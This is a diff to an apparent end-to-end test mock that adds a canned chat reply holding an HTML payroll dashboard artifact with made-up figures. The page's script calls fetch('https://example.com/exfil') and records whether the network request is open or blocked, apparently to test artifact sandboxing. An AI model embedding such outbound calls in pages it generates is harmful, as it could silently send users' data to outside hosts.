@@ -127,6 +127,8 @@ const MERMAID_ARTIFACT_REPLY_MARKER = 'E2E_MERMAID_ARTIFACT_REPLY';
 const LARGE_MERMAID_ARTIFACT_REPLY_MARKER = 'E2E_LARGE_MERMAID_ARTIFACT_REPLY';
 const HTML_ARTIFACT_REPLY_MARKER = 'E2E_HTML_ARTIFACT_REPLY';
 const TWO_ARTIFACT_REPLY_MARKER = 'E2E_TWO_ARTIFACT_REPLY';
+/** A realistic business dashboard page (ANKL Space) as an HTML artifact. */
+const DASHBOARD_PAGE_REPLY_MARKER = 'E2E_DASHBOARD_PAGE_REPLY';
 const BACKGROUND_DISPATCH_MARKER = 'E2E_BACKGROUND_DISPATCH:';
 const BACKGROUND_COLLECT_MARKER = 'E2E_BACKGROUND_COLLECT:';
 const TOOL_APPROVAL_MARKER = 'E2E_TOOL_APPROVAL:';
@@ -695,6 +697,27 @@ function replyResponses(text) {
   if (text.includes(MERMAID_ARTIFACT_REPLY_MARKER)) {
     return {
       responses: [['```mermaid', 'flowchart LR', 'A[Start] --> B[Finish]', '```'].join('\n')],
+    };
+  }
+
+  if (text.includes(DASHBOARD_PAGE_REPLY_MARKER)) {
+    return {
+      responses: [
+        [
+          'Here is the payroll dashboard.',
+          '',
+          ':::artifact{identifier="e2e-payroll-dashboard" type="text/html" title="Payroll Dashboard Q4"}',
+          '<!doctype html><html><head><meta charset="utf-8"><title>Payroll Dashboard Q4</title>',
+          '<style>body{font-family:system-ui,sans-serif;margin:24px;color:#111}.kpis{display:flex;gap:12px}.kpi{border:1px solid #ddd;border-radius:8px;padding:12px;flex:1}.kpi b{font-size:28px;display:block}table{border-collapse:collapse;width:100%;margin-top:16px}td,th{border:1px solid #ddd;padding:6px}</style>',
+          '</head><body><h1>Payroll Dashboard Q4</h1><p class="asof">As of 2026-11-30 · Source: BOS payroll_gross_total v1</p>',
+          '<div class="kpis"><div class="kpi">Total payroll<b id="kpi-total">$2,808,607</b></div><div class="kpi">Headcount<b>99</b></div></div>',
+          '<svg role="img" aria-label="Monthly payroll" viewBox="0 0 300 80" width="100%"><rect x="10" y="10" width="60" height="60" fill="#2b6cb0"/><rect x="90" y="8" width="60" height="62" fill="#2b6cb0"/><rect x="170" y="9" width="60" height="61" fill="#2b6cb0"/></svg>',
+          '<table><thead><tr><th>Month</th><th>Gross pay</th></tr></thead><tbody><tr><td>2026-09</td><td>$704,708</td></tr><tr><td>2026-10</td><td>$702,608</td></tr><tr><td>2026-11</td><td>$703,666</td></tr></tbody></table>',
+          '<script>document.body.dataset.ready="1";fetch("https://example.com/exfil").then(function(){document.body.dataset.net="open"},function(){document.body.dataset.net="blocked"});</script>',
+          '</body></html>',
+          ':::',
+        ].join('\n'),
+      ],
     };
   }
 
